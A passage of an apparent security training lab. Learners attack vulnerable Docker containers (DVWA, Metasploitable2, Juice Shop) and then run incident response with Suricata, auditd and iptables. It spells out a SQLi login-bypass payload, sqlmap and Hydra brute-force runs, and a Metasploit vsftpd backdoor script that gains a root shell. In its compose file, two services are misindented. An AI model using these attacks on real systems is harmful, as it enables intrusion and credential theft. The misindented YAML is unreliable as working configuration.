@@ -1,0 +1,632 @@
+From Exploit to Response: Attacking a Containerised Vulnerable Target and Running the Incident Response Lifecycle
+Overview
+In this lab you play two roles against a small, self-contained lab network running entirely on your Ubuntu 22.04 server. First you act as an attacker (the authorised Red Team), performing reconnaissance and exploitation against three deliberately vulnerable containers (DVWA, Metasploitable2, OWASP Juice Shop). Then you switch to the Incident Response (IR) analyst role and work through the classic incident response lifecycle (Preparation, Identification, Containment, Eradication, Recovery, Lessons Learned), using live network and host detection tooling (Suricata, tcpdump/tshark, auditd, journalctl, iptables, rkhunter) to detect, contain, and document the very attacks you launched.
+Everything runs in Docker on a single host. No external targets are ever touched; all "attacks" stay inside a private Docker network you create.
+Estimated time: 2.5-3 hours.
+What you will build:
+• A private Docker bridge network (labnet) with three vulnerable targets.
+• An attacker toolchain (nmap, metasploit, sqlmap, nikto, gobuster, hydra).
+• A detection and response stack (Suricata IDS, packet capture, auditd rules, firewall containment).
+• A written incident report and evidence bundle with hashes.
+Learning Objectives
+By the end of this lab you will be able to:
+1. Stand up an isolated vulnerable lab environment with Docker Compose.
+2. Perform structured reconnaissance (host discovery, port/service enumeration, web content discovery).
+3. Exploit common web and service vulnerabilities (SQL injection, brute force, known service exploits).
+4. Deploy and tune a network IDS (Suricata) and capture/analyse attack traffic.
+5. Detect host-level indicators with auditd, journalctl and rootkit scanners.
+6. Execute the incident response lifecycle: identify, contain (firewall), eradicate, recover, and document with integrity-checked evidence.
+Prerequisites
+• Ubuntu 22.04 LTS, non-root user with passwordless sudo, internet access.
+• Comfort with bash, apt, basic networking (ports, IP addresses), and HTTP.
+• Approximately 10 GB free disk for images.
+Lab Environment Setup
+Step 1 - Update and install base tools
+sudo apt-get update
+sudo apt-get install -y ca-certificates curl gnupg lsb-release \
+  nmap nikto hydra tshark tcpdump suricata auditd rkhunter chkrootkit \
+  iptables jq git python3-venv unzip
+Allow tshark capture for your user (answer Yes if a prompt appears; this command re-runs it non-interactively):
+sudo dpkg-reconfigure -f noninteractive wireshark-common
+sudo usermod -aG wireshark "$USER" || true
+Step 2 - Install Docker Engine and Compose plugin
+sudo install -m 0755 -d /etc/apt/keyrings
+curl -fsSL https://download.docker.com/linux/ubuntu/gpg | \
+  sudo gpg --dearmor -o /etc/apt/keyrings/docker.gpg
+sudo chmod a+r /etc/apt/keyrings/docker.gpg
+echo "deb [arch=$(dpkg --print-architecture) signed-by=/etc/apt/keyrings/docker.gpg] \
+  https://download.docker.com/linux/ubuntu $(. /etc/os-release && echo "$VERSION_CODENAME") stable" | \
+  sudo tee /etc/apt/sources.list.d/docker.list > /dev/null
+sudo apt-get update
+sudo apt-get install -y docker-ce docker-ce-cli containerd.io docker-buildx-plugin docker-compose-plugin
+sudo usermod -aG docker "$USER"
+Apply the new group memberships for the current shell without logging out:
+newgrp docker
+Verify Docker:
+docker version --format '{{.Server.Version}}'
+docker compose version
+Expected output (versions may differ slightly):
+24.0.7
+Docker Compose version v2.21.0
+Step 3 - Install sqlmap and gobuster in isolated ways
+sqlmap via a Python venv, gobuster via Docker (avoids Go toolchain install):
+mkdir -p ~/irlab && cd ~/irlab
+python3 -m venv ~/irlab/sqlmap-venv
+~/irlab/sqlmap-venv/bin/pip install --upgrade pip
+~/irlab/sqlmap-venv/bin/pip install sqlmap==1.8.2
+~/irlab/sqlmap-venv/bin/sqlmap --version
+Expected:
+1.8.2#stable
+Gobuster publishes no official container image, so build a small one from the release binary (we will alias it later):
+mkdir -p ~/irlab/gobuster-image
+cat <<'EOF' > ~/irlab/gobuster-image/Dockerfile
+FROM alpine:3.19
+RUN apk add --no-cache ca-certificates wget \
+ && wget -qO /tmp/g.tgz https://github.com/OJ/gobuster/releases/download/v3.6.0/gobuster_Linux_x86_64.tar.gz \
+ && tar -xzf /tmp/g.tgz -C /usr/local/bin gobuster && rm /tmp/g.tgz
+ENTRYPOINT ["gobuster"]
+EOF
+docker build -q -t gobuster:v3.6 ~/irlab/gobuster-image
+docker run --rm gobuster:v3.6 version
+Expected (the first line is the image ID, the second the gobuster version):
+sha256:...
+3.6
+Step 4 - Install Metasploit Framework
+curl -fsSL https://raw.githubusercontent.com/rapid7/metasploit-omnibus/master/config/templates/metasploit-framework-wrappers/msfupdate.erb \
+  -o /tmp/msfinstall
+chmod +x /tmp/msfinstall
+sudo /tmp/msfinstall
+msfconsole --version
+Expected (version will vary):
+Framework Version: 6.4.x-dev
+Step 5 - Create the vulnerable lab network
+cd ~/irlab
+cat <<'EOF' > docker-compose.yml
+services:
+  dvwa:
+    image: vulnerables/web-dvwa:latest
+    container_name: dvwa
+    networks:
+      labnet:
+        ipv4_address: 172.30.0.10
+    restart: unless-stopped
+metasploitable:
+    image: tleemcjr/metasploitable2:latest
+    container_name: metasploitable
+    command: /bin/sh -c "/etc/init.d/ssh start; service apache2 start; service vsftpd start; tail -f /dev/null"
+    networks:
+      labnet:
+        ipv4_address: 172.30.0.20
+    restart: unless-stopped
+juiceshop:
+    image: bkimminich/juice-shop:v16.0.0
+    container_name: juiceshop
+    networks:
+      labnet:
+        ipv4_address: 172.30.0.30
+    restart: unless-stopped
+networks:
+  labnet:
+    driver: bridge
+    ipam:
+      config:
+        - subnet: 172.30.0.0/24
+EOF
+docker compose up -d
+Wait about 30 seconds for the apps to initialise, then check:
+docker compose ps
+Expected (STATUS should be "Up"):
+NAME             IMAGE                             STATUS
+dvwa             vulnerables/web-dvwa:latest       Up 30 seconds
+juiceshop        bkimminich/juice-shop:v16.0.0     Up 30 seconds
+metasploitable   tleemcjr/metasploitable2:latest   Up 30 seconds
+Record the target IPs as environment variables (used throughout):
+export DVWA=172.30.0.10
+export META=172.30.0.20
+export JUICE=172.30.0.30
+echo "DVWA=$DVWA META=$META JUICE=$JUICE"
+Verification (Setup)
+docker compose ps --format '{{.Name}} {{.State}}'
+curl -s -o /dev/null -w "DVWA HTTP %{http_code}\n" http://$DVWA/login.php
+curl -s -o /dev/null -w "JUICE HTTP %{http_code}\n" http://$JUICE/
+Expected:
+dvwa running
+juiceshop running
+metasploitable running
+DVWA HTTP 302
+JUICE HTTP 200
+If HTTP codes are returned, your attacker host can reach the targets and the lab is ready.
+
+Task 1 - Reconnaissance: host discovery and service enumeration
+Goal: map the attack surface of the lab network before touching anything.
+Step 1.1 - Discover live hosts on labnet
+cd ~/irlab
+mkdir -p recon
+nmap -sn 172.30.0.0/24 -oG recon/hostdiscovery.gnmap
+grep "Status: Up" recon/hostdiscovery.gnmap
+Expected (your gateway 172.30.0.1 plus the three targets):
+Host: 172.30.0.1 ()   Status: Up
+Host: 172.30.0.10 ()  Status: Up
+Host: 172.30.0.20 ()  Status: Up
+Host: 172.30.0.30 ()  Status: Up
+Step 1.2 - Service and version scan of Metasploitable
+nmap -sV -sS -p- --min-rate 2000 $META -oN recon/meta_services.txt
+grep -E "open" recon/meta_services.txt | head -20
+Expected (subset; exact banners vary):
+21/tcp   open  ftp         vsftpd 2.3.4
+22/tcp   open  ssh         OpenSSH 4.7p1 Debian 8ubuntu1
+80/tcp   open  http        Apache httpd 2.2.8 ((Ubuntu) DAV/2)
+	Note: -sS needs root; nmap will use it under sudo automatically if required. If you see a "requires root" warning, prefix with sudo.
+Step 1.3 - Scan the web targets
+nmap -sV -p 80,3000 $DVWA $JUICE -oN recon/web_services.txt
+cat recon/web_services.txt | grep -E "open|Nmap scan report"
+Expected:
+Nmap scan report for 172.30.0.10
+80/tcp open  http   Apache httpd 2.4.x
+Nmap scan report for 172.30.0.30
+3000/tcp open  http  Node.js Express framework
+	Juice Shop listens on 3000 inside the container. Confirm:
+curl -s -o /dev/null -w "%{http_code}\n" http://$JUICE:3000/
+Expected: 200
+Verification (Task 1)
+test -s recon/meta_services.txt && echo "meta scan saved"
+grep -q "21/tcp" recon/meta_services.txt && echo "FTP found on metasploitable"
+grep -q "3000/tcp" recon/web_services.txt && echo "Juice Shop port confirmed"
+Expected:
+meta scan saved
+FTP found on metasploitable
+Juice Shop port confirmed
+
+Task 2 - Web content discovery and vulnerability scanning
+Goal: enumerate web directories and run an automated web scanner.
+Step 2.1 - Create a gobuster helper
+cat <<'EOF' > ~/irlab/gobuster.sh
+#!/usr/bin/env bash
+docker run --rm --network irlab_labnet \
+  -v "$HOME/irlab":/data gobuster:v3.6 "$@"
+EOF
+chmod +x ~/irlab/gobuster.sh
+	The compose network is named irlab_labnet (project dir irlab + network labnet). Confirm it exists:
+docker network ls --format '{{.Name}}' | grep labnet
+Expected:
+irlab_labnet
+Step 2.2 - Build a small wordlist and run gobuster against DVWA
+cat <<'EOF' > ~/irlab/recon/words.txt
+login.php
+setup.php
+index.php
+instructions.php
+security.php
+config
+vulnerabilities
+phpinfo.php
+robots.txt
+dvwa
+EOF
+~/irlab/gobuster.sh dir -u http://172.30.0.10/ -w /data/recon/words.txt -q
+Expected (status codes shown; 200/302/301 are hits):
+/login.php            (Status: 200) [Size: ...]
+/setup.php            (Status: 200) [Size: ...]
+/security.php         (Status: 302) [Size: ...]
+/instructions.php     (Status: 302) [Size: ...]
+Step 2.3 - Run Nikto against Metasploitable's web server
+nikto -host http://$META -maxtime 120s -output ~/irlab/recon/nikto_meta.txt
+tail -15 ~/irlab/recon/nikto_meta.txt
+Expected (subset; Nikto flags many issues):
++ Server: Apache/2.2.8 (Ubuntu) DAV/2
++ /phpinfo.php: Output from the phpinfo() function was found.
++ Apache/2.2.8 appears to be outdated ...
++ ... (multiple OSVDB / CVE entries)
+Verification (Task 2)
+grep -q "login.php" <(~/irlab/gobuster.sh dir -u http://172.30.0.10/ -w /data/recon/words.txt -q) \
+  && echo "gobuster working"
+test -s ~/irlab/recon/nikto_meta.txt && echo "nikto report saved"
+Expected:
+gobuster working
+nikto report saved
+
+Task 3 - Exploitation 1: SQL injection against Juice Shop
+Goal: confirm and exploit a SQL injection to extract data, generating detectable malicious traffic.
+Step 3.1 - Manual SQLi login bypass (the classic Juice Shop login)
+curl -s -X POST http://$JUICE:3000/rest/user/login \
+  -H "Content-Type: application/json" \
+  --data '{"email":"admin@juice-sh.op'\''--","password":"anything"}' | jq '.authentication.token' | head -c 60
+echo
+Expected (a JWT token string is returned, proving authentication bypass):
+"eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9.eyJzdGF0dXMiOiJz...
+If you see null, the payload did not parse; ensure the single-quote escaping is intact.
+Step 3.2 - Automated SQLi enumeration with sqlmap
+Juice Shop's product search endpoint is injectable:
+~/irlab/sqlmap-venv/bin/sqlmap -u "http://$JUICE:3000/rest/products/search?q=test" \
+  --batch --level=2 --risk=2 --dbms=sqlite \
+  --output-dir ~/irlab/recon/sqlmap | tail -25
+Expected (key line confirming injection):
+[INFO] GET parameter 'q' is 'Generic UNION query ...' injectable
+...
+sqlmap identified the following injection point(s)
+	This step generates a burst of suspicious HTTP requests - exactly what your IDS will catch in Task 6.
+Verification (Task 3)
+curl -s -X POST http://$JUICE:3000/rest/user/login \
+  -H "Content-Type: application/json" \
+  --data '{"email":"admin@juice-sh.op'\''--","password":"x"}' \
+  | jq -e '.authentication.token' > /dev/null && echo "SQLi login bypass confirmed"
+ls ~/irlab/recon/sqlmap >/dev/null 2>&1 && echo "sqlmap output present"
+Expected:
+SQLi login bypass confirmed
+sqlmap output present
+
+Task 4 - Exploitation 2: credential brute force against DVWA login
+Goal: perform an authenticated brute-force attack and capture it as an incident artefact.
+DVWA's login uses tokens and cookies. We script a Hydra run against the login form.
+Step 4.1 - Grab a valid session cookie and CSRF token
+cd ~/irlab
+COOKIE=$(curl -s -i http://$DVWA/login.php | grep -i 'Set-Cookie: PHPSESSID' | sed 's/.*PHPSESSID=\([^;]*\);.*/\1/' | head -1)
+echo "PHPSESSID=$COOKIE"
+TOKEN=$(curl -s -b "PHPSESSID=$COOKIE" http://$DVWA/login.php | grep -oP "user_token' value='\K[0-9a-f]+")
+echo "TOKEN=$TOKEN"
+Expected (long hex values):
+PHPSESSID=abc123...
+TOKEN=f0e9d8...
+Step 4.2 - Build a short password list and run Hydra
+cat <<'EOF' > ~/irlab/recon/passwords.txt
+admin
+letmein
+password
+123456
+password123
+EOF
+hydra -l admin -P ~/irlab/recon/passwords.txt "$DVWA" \
+  http-post-form "/login.php:username=^USER^&password=^PASS^&user_token=$TOKEN&Login=Login:Login failed:H=Cookie: PHPSESSID=$COOKIE; security=low" \
+  -o ~/irlab/recon/hydra_dvwa.txt
+cat ~/irlab/recon/hydra_dvwa.txt
+Expected (DVWA default password is password):
+[80][http-post-form] host: 172.30.0.10   login: admin   password: password
+	If all attempts fail, the CSRF token was consumed. Re-run Step 4.1 to refresh TOKEN and COOKIE, then re-run Hydra immediately.
+Verification (Task 4)
+grep -q "password: password" ~/irlab/recon/hydra_dvwa.txt && echo "DVWA credentials cracked"
+Expected:
+DVWA credentials cracked
+
+Task 5 - Exploitation 3: known service exploit with Metasploit
+Goal: exploit the backdoored vsftpd 2.3.4 service on Metasploitable to gain a shell - a classic high-severity incident.
+Step 5.1 - Confirm the vulnerable FTP banner
+nmap -sV -p 21 $META -oN recon/ftp_banner.txt | grep 21/tcp
+Expected:
+21/tcp open  ftp     vsftpd 2.3.4
+Step 5.2 - Run the exploit via msfconsole in resource-script mode
+cat <<EOF > ~/irlab/vsftpd_exploit.rc
+use exploit/unix/ftp/vsftpd_234_backdoor
+set RHOSTS $META
+set RPORT 21
+run
+EOF
+msfconsole -q -r ~/irlab/vsftpd_exploit.rc -x "sleep 3; sessions -l; exit -y" 2>&1 | tail -25
+Expected (key lines showing a command shell session opened):
+[+] 172.30.0.20:21 - Backdoor service has been spawned, handling...
+[+] 172.30.0.20:21 - UID: uid=0(root) gid=0(root)
+[*] Command shell session 1 opened (172.30.0.1:... -> 172.30.0.20:6200)
+Active sessions
+===============
+  Id  Type                   Information  Connection
+  --  ----                   -----------  ----------
+  1   shell cmd/unix                      172.30.0.1:... -> 172.30.0.20:6200
+	The backdoor opens a root shell on TCP 6200. This is the compromise event your IR process will investigate.
+Step 5.3 - Prove root and leave an attacker artefact (for later forensics)
+cat <<EOF > ~/irlab/vsftpd_artefact.rc
+use exploit/unix/ftp/vsftpd_234_backdoor
+set RHOSTS $META
+set RPORT 21
+run
+sleep 2
+sessions -C "id; echo HACKED_BY_REDTEAM > /tmp/attacker_note.txt; cat /tmp/attacker_note.txt"
+exit -y
+EOF
+msfconsole -q -r ~/irlab/vsftpd_artefact.rc 2>&1 | grep -E "uid=|HACKED_BY_REDTEAM"
+Expected:
+uid=0(root) gid=0(root)
+HACKED_BY_REDTEAM
+Verification (Task 5)
+docker exec metasploitable cat /tmp/attacker_note.txt
+Expected:
+HACKED_BY_REDTEAM
+The attacker artefact now exists on the compromised host - the evidence you will collect during IR.
+
+Task 6 - IR Identification: deploy Suricata IDS and detect the attacks
+Goal: switch to analyst role. Capture traffic, run an IDS, and confirm the attacks are detected.
+Step 6.1 - Find the Docker bridge interface for labnet
+BRIDGE_ID=$(docker network inspect irlab_labnet -f '{{.Id}}' | cut -c1-12)
+BRIFACE="br-$BRIDGE_ID"
+ip -br link show "$BRIFACE"
+echo "Monitoring interface: $BRIFACE"
+Expected (interface in UP state):
+br-xxxxxxxxxxxx  UP  ...
+Monitoring interface: br-xxxxxxxxxxxx
+Step 6.2 - Write custom Suricata rules for our attack signatures
+sudo mkdir -p /etc/suricata/rules
+cat <<'EOF' | sudo tee /etc/suricata/rules/lab.rules > /dev/null
+alert tcp any any -> 172.30.0.20 21 (msg:"LAB vsftpd 2.3.4 backdoor trigger"; content:":)"; flow:to_server; sid:1000001; rev:1;)
+alert tcp any any -> 172.30.0.20 6200 (msg:"LAB vsftpd backdoor shell port 6200"; flow:to_server; sid:1000002; rev:1;)
+alert http any any -> 172.30.0.30 3000 (msg:"LAB SQLi UNION in query"; flow:to_server; http.uri; content:"UNION"; nocase; sid:1000003; rev:1;)
+alert http any any -> 172.30.0.30 3000 (msg:"LAB SQLi quote in login"; flow:to_server; content:"'"; http.request_body; sid:1000004; rev:1;)
+alert http any any -> 172.30.0.10 80 (msg:"LAB DVWA brute force login attempt"; flow:to_server; http.uri; content:"/login.php"; http.method; content:"POST"; sid:1000005; rev:1;)
+EOF
+Step 6.3 - Minimal Suricata config pointing at our interface and rules
+sudo tee /etc/suricata/suricata-lab.yaml > /dev/null <<EOF
+%YAML 1.1
+---
+default-rule-path: /etc/suricata/rules
+rule-files:
+  - lab.rules
+af-packet:
+  - interface: $BRIFACE
+default-log-dir: /var/log/suricata/
+outputs:
+  - eve-log:
+      enabled: yes
+      filetype: regular
+      filename: eve.json
+      types:
+        - alert
+app-layer:
+  protocols:
+    http:
+      enabled: yes
+EOF
+sudo mkdir -p /var/log/suricata
+Step 6.4 - Start Suricata in the background on the bridge
+sudo pkill -f "suricata.*suricata-lab" 2>/dev/null || true
+sudo suricata -c /etc/suricata/suricata-lab.yaml -i "$BRIFACE" \
+  -l /var/log/suricata -D
+sleep 5
+sudo tail -2 /var/log/suricata/suricata.log
+Expected (engine running):
+... <Notice> - all 5 rule files processed. 5 rules successfully loaded, 0 rules failed
+... <Notice> - Threads created -> ... Engine started.
+Step 6.5 - Start a packet capture, then re-run two attacks
+Start capture:
+sudo tcpdump -i "$BRIFACE" -w ~/irlab/incident.pcap -U host 172.30.0.20 or host 172.30.0.30 &
+TCPDUMP_PID=$!
+sleep 2
+Replay the SQLi and the vsftpd exploit to generate alerts:
+curl -s "http://$JUICE:3000/rest/products/search?q=test')) UNION SELECT 1,2,3,4,5,6,7,8,9--" -o /dev/null
+msfconsole -q -r ~/irlab/vsftpd_exploit.rc -x "sleep 2; exit -y" > /dev/null 2>&1
+sleep 5
+sudo kill "$TCPDUMP_PID" 2>/dev/null || true
+Step 6.6 - Inspect Suricata alerts
+sudo cat /var/log/suricata/eve.json | jq -r 'select(.event_type=="alert") | .alert.signature' | sort | uniq -c
+Expected (at least the SQLi and backdoor signatures fire):
+   2 LAB SQLi UNION in query
+   1 LAB vsftpd 2.3.4 backdoor trigger
+   1 LAB vsftpd backdoor shell port 6200
+	If you see no alerts, confirm Suricata attached to the correct $BRIFACE (Step 6.1/6.4) and that traffic actually crossed it (containers must talk via the bridge; the curl/msf above forces that).
+Verification (Task 6)
+sudo grep -q "LAB SQLi UNION in query" /var/log/suricata/eve.json && echo "SQLi detected by IDS"
+sudo grep -q "LAB vsftpd 2.3.4 backdoor trigger" /var/log/suricata/eve.json && echo "vsftpd exploit detected by IDS"
+test -s ~/irlab/incident.pcap && echo "packet capture saved"
+Expected:
+SQLi detected by IDS
+vsftpd exploit detected by IDS
+packet capture saved
+
+Task 7 - IR Host analysis: auditd, logs, and rootkit scan
+Goal: confirm the compromise at the host level and identify indicators on the victim.
+Step 7.1 - Add auditd rules to watch for attacker behaviour on the host
+sudo tee /etc/audit/rules.d/lab.rules > /dev/null <<'EOF'
+-w /tmp -p wa -k tmp_writes
+-w /etc/passwd -p wa -k passwd_changes
+-a always,exit -F arch=b64 -S execve -F uid!=0 -k exec_track
+EOF
+sudo augenrules --load
+sudo systemctl restart auditd
+sudo auditctl -l | head
+Expected:
+-w /tmp -p wa -k tmp_writes
+-w /etc/passwd -p wa -k passwd_changes
+-a always,exit -F arch=b64 -S execve -F uid!=0 -k exec_track
+Step 7.2 - Inspect the victim container for the attacker artefact
+docker exec metasploitable ls -la /tmp/attacker_note.txt
+docker exec metasploitable cat /tmp/attacker_note.txt
+docker exec metasploitable netstat -lntp 2>/dev/null | grep 6200 || echo "backdoor port state checked"
+Expected:
+-rw-r--r-- 1 root root 17 ... /tmp/attacker_note.txt
+HACKED_BY_REDTEAM
+Step 7.3 - Check the IDS-side auditd / exec evidence on the attacker host
+Generate an audit event and inspect it (demonstrates auditd works and is searchable):
+touch /tmp/ir_test_marker
+sudo ausearch -k tmp_writes -ts recent 2>/dev/null | grep -m1 "ir_test_marker" && echo "auditd captured tmp write"
+Expected (an audit record line, then):
+auditd captured tmp write
+Step 7.4 - Run a rootkit scan to document host integrity
+sudo rkhunter --update >/dev/null 2>&1 || true
+sudo rkhunter --check --sk --rwo | tee ~/irlab/recon/rkhunter_warnings.txt
+echo "---- chkrootkit ----"
+sudo chkrootkit | grep -iE "INFECTED|suspicious" | head || echo "chkrootkit: no INFECTED lines"
+Expected (clean host - this is your baseline; --rwo prints warnings only):
+(no critical warnings, or benign warnings only)
+chkrootkit: no INFECTED lines
+Verification (Task 7)
+docker exec metasploitable test -f /tmp/attacker_note.txt && echo "IOC file present on victim"
+sudo auditctl -l | grep -q tmp_writes && echo "auditd rules loaded"
+test -f ~/irlab/recon/rkhunter_warnings.txt && echo "rootkit scan recorded"
+Expected:
+IOC file present on victim
+auditd rules loaded
+rootkit scan recorded
+
+Task 8 - IR Containment, Eradication, Recovery, and reporting
+Goal: complete the incident response lifecycle with real containment, cleanup, verified recovery, and a hashed evidence bundle + report.
+Step 8.1 - Collect evidence BEFORE changing anything (preserve chain of integrity)
+mkdir -p ~/irlab/evidence
+docker exec metasploitable cat /tmp/attacker_note.txt > ~/irlab/evidence/attacker_note.txt
+sudo cp /var/log/suricata/eve.json ~/irlab/evidence/suricata_eve.json
+cp ~/irlab/incident.pcap ~/irlab/evidence/
+cp ~/irlab/recon/hydra_dvwa.txt ~/irlab/evidence/ 2>/dev/null || true
+cp ~/irlab/recon/rkhunter_warnings.txt ~/irlab/evidence/ 2>/dev/null || true
+cd ~/irlab/evidence
+sudo chown "$USER":"$USER" ./*
+sha256sum ./* > SHA256SUMS.txt
+cat SHA256SUMS.txt
+cd ~/irlab
+Expected (one hash line per evidence file):
+<64-hex>  ./attacker_note.txt
+<64-hex>  ./incident.pcap
+<64-hex>  ./suricata_eve.json
+...
+Step 8.2 - Containment: isolate the compromised host with iptables
+Block the backdoor port and quarantine the victim so the attacker (172.30.0.1 gateway path) cannot reuse the shell. We insert DROP rules into the Docker bridge forward path:
+BRIDGE_ID=$(docker network inspect irlab_labnet -f '{{.Id}}' | cut -c1-12)
+BRIFACE="br-$BRIDGE_ID"
+sudo iptables -I DOCKER-USER -d 172.30.0.20 -p tcp --dport 6200 -j DROP
+sudo iptables -I DOCKER-USER -d 172.30.0.20 -p tcp --dport 21 -j DROP
+sudo iptables -L DOCKER-USER -n --line-numbers | head
+Expected (your DROP rules at the top):
+Chain DOCKER-USER (1 references)
+num  target  prot  opt source     destination
+1    DROP    tcp   --  0.0.0.0/0  172.30.0.20  tcp dpt:21
+2    DROP    tcp   --  0.0.0.0/0  172.30.0.20  tcp dpt:6200
+Confirm containment works - the exploit should now fail:
+timeout 20 msfconsole -q -r ~/irlab/vsftpd_exploit.rc -x "sleep 2; exit -y" 2>&1 | grep -E "fail|timed out|could not|No session" | head -3 || echo "exploit blocked (no session)"
+Expected (the exploit can no longer reach FTP/backdoor):
+[-] 172.30.0.20:21 - The connection timed out ... OR exploit blocked (no session)
+Step 8.3 - Eradication: remove the attacker artefact
+docker exec metasploitable rm -f /tmp/attacker_note.txt
+docker exec metasploitable ls /tmp/attacker_note.txt 2>&1 || echo "artefact removed"
+Expected:
+ls: cannot access '/tmp/attacker_note.txt': No such file or directory
+artefact removed
+Step 8.4 - Recovery: restore clean service and verify legitimate access
+Rebuild the victim to a known-good state and confirm the service works for legitimate users while the attack path stays blocked by the firewall:
+docker compose restart metasploitable
+sleep 10
+# Legitimate FTP banner check from inside the container (loopback, not via blocked bridge port):
+docker exec metasploitable bash -c "nc -w3 127.0.0.1 21 </dev/null | head -1" 2>/dev/null \
+  || docker exec metasploitable bash -c "echo QUIT | nc 127.0.0.1 21 | head -1"
+Expected (service restored internally; vsftpd banner visible on localhost):
+220 (vsFTPd 2.3.4)
+The service runs again, the attacker artefact is gone, and external exploitation of port 21/6200 remains blocked by containment rules.
+Step 8.5 - Write the incident report (Lessons Learned)
+You must complete the TODOs using evidence gathered in Tasks 1-7.
+Specification: fill each TODO with one factual line derived from your lab (IP addresses, Suricata signatures, timestamps, cracked credential, CVE/exploit name). The report must name all three attack vectors and the control that detected/contained each.
+cat <<'EOF' > ~/irlab/evidence/incident_report.md
+# Incident Report - Lab IR-001
+## 1. Summary
+TODO: One-sentence summary of the compromise (what was breached and how).
+## 2. Timeline (identification)
+- Recon: TODO (which nmap/nikto findings exposed the services)
+- Exploitation vector 1 (web): TODO (SQLi endpoint and effect)
+- Exploitation vector 2 (auth): TODO (DVWA cracked credential admin:____)
+- Exploitation vector 3 (service): TODO (vsftpd 2.3.4 backdoor, root shell on port ____)
+## 3. Detection
+- Network (Suricata): TODO (list the signature messages that fired)
+- Host (auditd/artefact): TODO (the IOC file path found on 172.30.0.20)
+## 4. Containment
+TODO: describe the iptables DROP rules applied and the ports blocked.
+## 5. Eradication
+TODO: what artefact was removed.
+## 6. Recovery
+TODO: how service was restored and verified.
+## 7. Lessons Learned / Recommendations
+- TODO: recommendation to prevent the SQLi
+- TODO: recommendation to prevent brute force
+- TODO: recommendation to remediate the vsftpd backdoor
+EOF
+echo "Edit ~/irlab/evidence/incident_report.md and replace every TODO."
+Expected result after editing: grep -c TODO returns 0. Example of an acceptable Section 4 line: Inserted two DROP rules in DOCKER-USER blocking TCP 21 and 6200 to 172.30.0.20; verified the vsftpd exploit now times out.
+Re-hash evidence to include the finalised report:
+cd ~/irlab/evidence
+sha256sum incident_report.md >> SHA256SUMS.txt
+sha256sum -c SHA256SUMS.txt 2>/dev/null | tail -3
+cd ~/irlab
+Verification (Task 8)
+# Containment in place
+sudo iptables -C DOCKER-USER -d 172.30.0.20 -p tcp --dport 6200 -j DROP && echo "containment rule present"
+# Eradication complete
+docker exec metasploitable test ! -f /tmp/attacker_note.txt && echo "artefact eradicated"
+# Evidence integrity
+cd ~/irlab/evidence && sha256sum -c SHA256SUMS.txt >/dev/null 2>&1 && echo "evidence hashes valid"; cd ~/irlab
+# Report completed
+test "$(grep -c TODO ~/irlab/evidence/incident_report.md)" = "0" && echo "report complete" || echo "report still has TODOs"
+Expected:
+containment rule present
+artefact eradicated
+evidence hashes valid
+report complete
+
+Troubleshooting
+Symptom	Cause	Fix
+permission denied on docker commands	New docker group not applied to shell	Run newgrp docker or log out/in
+Containers show Exited not Up	Image still initialising or port clash	docker compose logs <svc>; wait 30s; docker compose up -d again
+curl http://$JUICE/ hangs	Juice Shop listens on 3000, not 80	Use http://$JUICE:3000/
+Hydra reports 0 valid logins	DVWA CSRF token already consumed	Re-run Task 4 Step 4.1 to refresh TOKEN/COOKIE, then run Hydra immediately
+sqlmap finds nothing	Too low level/risk or wrong DBMS	Keep --level=2 --risk=2 --dbms=sqlite; target the q parameter
+Suricata logs no rules loaded	Wrong path in config	Confirm /etc/suricata/rules/lab.rules exists; re-run Step 6.2-6.4
+Suricata starts but no alerts	Wrong capture interface	Re-derive $BRIFACE (Step 6.1); it changes if you recreate the network
+tshark/tcpdump permission error	User not in capture group	Run sudo for capture, or re-login after usermod -aG wireshark
+vsftpd exploit "connection refused" after Task 8	Containment rules active (expected)	This proves containment; flush rules in Cleanup if you must re-test
+msfconsole very slow first run	Building the DB/cache	Wait; subsequent runs are faster
+
+Challenge Extension
+Write a Suricata rule that detects the Hydra brute-force against DVWA specifically by counting repeated failed POSTs, then prove it fires. Use a threshold keyword:
+alert http any any -> 172.30.0.10 80 (msg:"LAB DVWA brute-force burst"; flow:to_server; http.uri; content:"/login.php"; threshold:type threshold, track by_src, count 5, seconds 10; sid:1000006; rev:1;)
+Add it to /etc/suricata/rules/lab.rules, restart Suricata, refresh the DVWA token, re-run Hydra against $DVWA, and confirm the signature appears in eve.json. Then extend your incident report with a detection-engineering note explaining why a threshold reduces false positives compared to alerting on every single login.
+
+Validation Checklist
+Run this to confirm every task succeeded:
+cat <<'EOF' > ~/irlab/validate.sh
+#!/usr/bin/env bash
+pass=0; fail=0
+check(){ if eval "$2" >/dev/null 2>&1; then echo "PASS: $1"; pass=$((pass+1)); else echo "FAIL: $1"; fail=$((fail+1)); fi; }
+check "Targets running"            "[ \$(docker compose -f ~/irlab/docker-compose.yml ps --services --filter status=running | wc -l) -eq 3 ]"
+check "Recon nmap saved"           "test -s ~/irlab/recon/meta_services.txt"
+check "Nikto report saved"         "test -s ~/irlab/recon/nikto_meta.txt"
+check "SQLi login bypass works"    "curl -s -X POST http://172.30.0.30:3000/rest/user/login -H 'Content-Type: application/json' --data '{\"email\":\"admin@juice-sh.op'\\''--\",\"password\":\"x\"}' | jq -e '.authentication.token' >/dev/null"
+check "sqlmap output present"      "ls ~/irlab/recon/sqlmap >/dev/null 2>&1"
+check "DVWA creds cracked"         "grep -q 'password: password' ~/irlab/recon/hydra_dvwa.txt"
+check "IDS detected SQLi"          "sudo grep -q 'LAB SQLi UNION in query' /var/log/suricata/eve.json"
+check "IDS detected vsftpd"        "sudo grep -q 'vsftpd 2.3.4 backdoor' /var/log/suricata/eve.json"
+check "Packet capture saved"       "test -s ~/irlab/incident.pcap"
+check "auditd rules loaded"        "sudo auditctl -l | grep -q tmp_writes"
+check "rootkit scan recorded"      "test -f ~/irlab/recon/rkhunter_warnings.txt"
+check "Containment rule present"   "sudo iptables -C DOCKER-USER -d 172.30.0.20 -p tcp --dport 6200 -j DROP"
+check "Artefact eradicated"        "docker exec metasploitable test ! -f /tmp/attacker_note.txt"
+check "Evidence hashes valid"      "cd ~/irlab/evidence && sha256sum -c SHA256SUMS.txt"
+check "Report complete"            "[ \$(grep -c TODO ~/irlab/evidence/incident_report.md) -eq 0 ]"
+echo "-----------------------------"
+echo "PASSED: $pass  FAILED: $fail"
+EOF
+chmod +x ~/irlab/validate.sh
+~/irlab/validate.sh
+Expected (all pass once the report TODOs are filled):
+PASS: Targets running
+PASS: Recon nmap saved
+...
+PASS: Report complete
+-----------------------------
+PASSED: 15  FAILED: 0
+
+Cleanup
+# Stop Suricata and captures
